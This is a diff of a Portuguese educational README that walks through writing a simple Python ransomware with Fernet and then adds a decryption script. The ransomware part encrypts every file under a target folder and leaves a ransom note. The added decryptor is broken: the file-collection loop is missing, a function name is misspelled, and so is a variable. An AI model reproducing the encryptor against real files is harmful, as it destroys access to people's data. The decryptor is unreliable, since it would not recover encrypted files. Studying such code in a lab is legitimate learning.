@@ -16,6 +16,8 @@ O ransoware é um código malicioso que criptografa os dados ou sistemas ao um t
  
  Antes será criado uma pasta onde havera dois arquivos para ser nossas vitima.
  
+ <img width="179" height="133" alt="ranso" src="https://github.com/user-attachments/assets/d15c5895-b7c1-41d2-9470-c17bab0c69c0" />
+ 
 ```ruby
 #Será importado bibliotecas especificas como a cryptography.fernet e a os.
 from cryptography.fernet import Fernet
@@ -46,7 +48,7 @@ def encontrar_arquivos(diretorio):
     for raiz, _, arquivos in os.walk(diretorio):
        for name in arquivos:
            caminho = os.path.join(raiz, name)
-           if name != "Ransoware.py" and not name.endswith(".key"):
+           if name != "ranso.py" and not name.endswith(".key"):
                 list.append(caminho)
     return list
 
@@ -61,12 +63,63 @@ def criar_mensagem_resgate():
 def main():
     gerar_chave()
     chave = carregar_chave()
-    arquivos = encontrar_arquivos("test_files")
+    arquivos = encontrar_arquivos("Files_victim")
     for arquivo in arquivos:
         criptografar_arquivo(arquivo, chave)
     criar_mensagem_resgate()
-    print("Ransoware executado com sucesso")
+    print("Ransoware executado!")
 if __name__=="__main__":
       main()
 ````
-Com tudo pronto basta executa-lo. No VS Code você pode executar via terminal na própria IDE ou aperta em um botão de play.
+**Com tudo pronto basta executa-lo.** </br>
+No VS Code você pode executar via terminal na própria IDE digitando `python` depois o arquivo ou aperta em um botão de run.
+
++ Quando executado mostrara á mensagem de sucesso e ira gerar a chave e criptografar os arquivos do `Files_victim`.
+
+**Vamos agora descriptografar os arquivos.**
+````ruby
+#Sera usado a biblioteca cryptography.fernet e a os
+from cryptography.fernet import Fernet
+import os
+
+#Sera carregado a chave gerada no ransoware
+def carregar_chave():
+    return open("chave.key", "rb").read()
+
+#Instruçao de descriptografia
+def descriptografar_arquivo(arquivo, chave):
+    f = Fernet(chave)
+    with open(arquivo, "rb") as file:
+         dados = file.read()
+         dados_descriptografados = f.decrypt(dados)
+    with open (arquivo, "wb") as file:
+        file.write(dados_descriptografados)
+
+#Usaremos o mesma instruçao para encontrar arquivos do ransoware.
+def encontar_arquivos(diretorio):
+    lista = []
+    for raiz, _,arquivos in os.walk(diretorio):
+        for name in arquivos:
+            caminho = os.path.join(raiz, name)
+            if name != "ranso.py" and not name.endswith(".key"):
+    return lista
+
+#Instruçoes de ordem do codigo
+def main():
+    chave = carregar_chave()
+    arquivos = encontrar_arquivos("Files_victim")
+     for arquivo in arquivos:
+         descriptografar_arquivo(arqivo, chave)
+         print("Descriptado")
+if __name__=="__main__":
+    main()
+````
+É só executa que os arquivos serão descriptografados
+
+🎉 E conseguimos, visualizamos como funciona o malware **Ransoware** e como descriptografa os arquivos criptografados por ele.
+
+
+# ⌨ Keylogger
+
+
+
